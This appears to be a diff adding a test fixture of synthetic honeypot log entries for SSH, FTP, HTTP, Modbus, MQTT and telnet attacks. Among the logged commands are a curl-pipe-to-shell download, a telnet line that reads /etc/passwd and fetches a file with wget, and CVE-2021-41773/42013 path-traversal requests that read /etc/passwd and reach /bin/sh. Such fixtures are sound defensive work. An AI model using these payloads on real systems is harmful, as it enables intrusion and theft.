@@ -1,0 +1,52 @@
+ssh:
+  - {timestamp: "2026-06-01T10:00:00.850612Z", protocol: ssh, ip: 203.0.113.10, action: Login failed, user: root, port: 40001}
+  - {timestamp: "2026-06-01T10:00:03.060546Z", protocol: ssh, ip: 203.0.113.10, action: Login failed, user: ghost user, port: 40002}
+  - {timestamp: "2026-06-01T10:00:04.112233Z", protocol: ssh, ip: 203.0.113.10, action: Login failed, user: root, port: 40003}
+  - {timestamp: "2026-06-01T10:00:04.112233Z", protocol: ssh, ip: 203.0.113.10, action: Login failed, user: root, port: 40003, occurrence: 2}
+  - {timestamp: "2026-06-01T10:00:05.535880Z", protocol: ssh, ip: 203.0.113.10, action: Login successful, user: user, port: 40004}
+  - {timestamp: "2026-06-01T10:00:10.638217Z", protocol: ssh, ip: 203.0.113.10, action: id, user: user, kind: command}
+  - {timestamp: "2026-06-01T10:00:12.642565Z", protocol: ssh, ip: 203.0.113.10, action: "curl http://198.51.100.200/x.sh | sh", user: user, kind: command}
+
+ftp:
+  - {timestamp: "2026-06-01T10:01:00.000000Z", protocol: ftp, ip: 203.0.113.20, action: Connection established}
+  - {timestamp: "2026-06-01T10:01:01.000000Z", protocol: ftp, ip: 203.0.113.20, action: Login failed, user: backup}
+  - {timestamp: "2026-06-01T10:01:04.000000Z", protocol: ftp, ip: 203.0.113.20, action: Login successful, user: share}
+  - {timestamp: "2026-06-01T10:01:05.000000Z", protocol: ftp, ip: 203.0.113.20, action: LIST, user: share}
+  - {timestamp: "2026-06-01T10:01:06.000000Z", protocol: ftp, ip: 203.0.113.20, action: PUT /mal ware.sh (10 bytes), user: share}
+  - {timestamp: "2026-06-01T10:01:07.000000Z", protocol: ftp, ip: 203.0.113.20, action: GET /secret.txt (failed), user: share}
+  - {timestamp: "2026-06-01T10:01:08.000000Z", protocol: ftp, ip: 203.0.113.20, action: DELETE mal ware.sh, user: share}
+
+http:
+  - {timestamp: "2026-06-01T10:02:00.000000Z", protocol: http, ip: 203.0.113.30, action: GET, path: /wp-login.php, user-agent: 'sqlmap/1.7 "quoted"', status: 404}
+  - {timestamp: "2026-06-01T10:02:01.000000Z", protocol: http, ip: 203.0.113.30, action: GET, path: /.env, status: 404}
+  - {timestamp: "2026-06-01T10:02:02.000000Z", protocol: http, ip: 203.0.113.30, action: POST, path: "/admin?u=a%20b", status: 405}
+  - {timestamp: "2026-06-01T10:02:03.000000Z", protocol: http, ip: 203.0.113.30, action: INVALID, path: "\x16\x03\x01\x02\0\x01\0", status: 400}
+  - {timestamp: "2026-06-01T10:02:04.000000Z", protocol: http, ip: 198.51.100.30, action: GET, path: /, user-agent: Mozilla/5.0, status: 200}
+
+modbus:
+  - {timestamp: "2026-06-01T10:03:01.000000Z", protocol: modbus, ip: 203.0.113.40, action: Connection established}
+  - {timestamp: "2026-06-01T10:03:01.000000Z", protocol: modbus, ip: 203.0.113.40, action: Read request - Read Holding Registers}
+  - {timestamp: "2026-06-01T10:03:02.000000Z", protocol: modbus, ip: 203.0.113.40, action: Write request - Write Single Register}
+  - {timestamp: "2026-06-01T10:03:03.000000Z", protocol: modbus, ip: 203.0.113.40, action: Connection closed}
+
+mqtt:
+  - {timestamp: "2026-06-01T10:04:01.000000Z", protocol: mqtt, ip: 203.0.113.50, action: Client connected}
+  - {timestamp: "2026-06-01T10:04:02.000000Z", protocol: mqtt, ip: 203.0.113.50, action: 'Subscribe to "#"', user: bot 1}
+  - {timestamp: "2026-06-01T10:04:03.000000Z", protocol: mqtt, ip: 203.0.113.50, action: 'Publish to "cmd/x" (5 bytes)', user: bot 1}
+  - {timestamp: "2026-06-01T10:04:04.000000Z", protocol: mqtt, ip: 203.0.113.50, action: Client disconnected, user: bot 1}
+
+telnet:
+  - {timestamp: "2026-06-01T10:05:03.558819Z", protocol: telnet, ip: 203.0.113.60, action: Login failed}
+  - {timestamp: "2026-06-01T10:05:10.307134Z", protocol: telnet, ip: 203.0.113.60, action: Login successful, user: user}
+  - {timestamp: "2026-06-01T10:05:12.323880Z", protocol: telnet, ip: 203.0.113.60, action: "cat /etc/passwd; wget http://198.51.100.200/m", user: user, kind: command}
+
+cve-2026-24061:
+  - {timestamp: "2026-06-01T10:06:00.307134Z", protocol: telnet, ip: 203.0.113.70, action: Root login successful, user: root, cve: CVE-2026-24061}
+  - {timestamp: "2026-06-01T10:06:02.100000Z", protocol: telnet, ip: 203.0.113.70, action: uname -a, user: root, kind: command, cve: CVE-2026-24061}
+
+cve-2021-41773:
+  - {timestamp: "2026-06-01T10:07:00.383948Z", protocol: http, ip: 198.51.100.80, action: GET, path: /, user-agent: Mozilla/5.0, status: 200}
+  - {timestamp: "2026-06-01T10:07:01.387567Z", protocol: http, ip: 203.0.113.80, action: GET, path: "/icons/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd", user-agent: curl/8.5.0, status: 200, cve: CVE-2021-41773}
+  - {timestamp: "2026-06-01T10:07:02.387567Z", protocol: http, ip: 203.0.113.80, action: POST, path: "/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh", user-agent: curl/8.5.0, status: 200, cve: CVE-2021-41773}
+  - {timestamp: "2026-06-01T10:07:02.387567Z", protocol: http, ip: 203.0.113.80, action: id, user: daemon, kind: command, status: 200, cve: CVE-2021-41773}
+  - {timestamp: "2026-06-01T10:07:03.387567Z", protocol: http, ip: 203.0.113.81, action: GET, path: "/cgi-bin/%%32%65%%32%65/%%32%65%%32%65/etc/passwd", status: 404, cve: CVE-2021-42013}
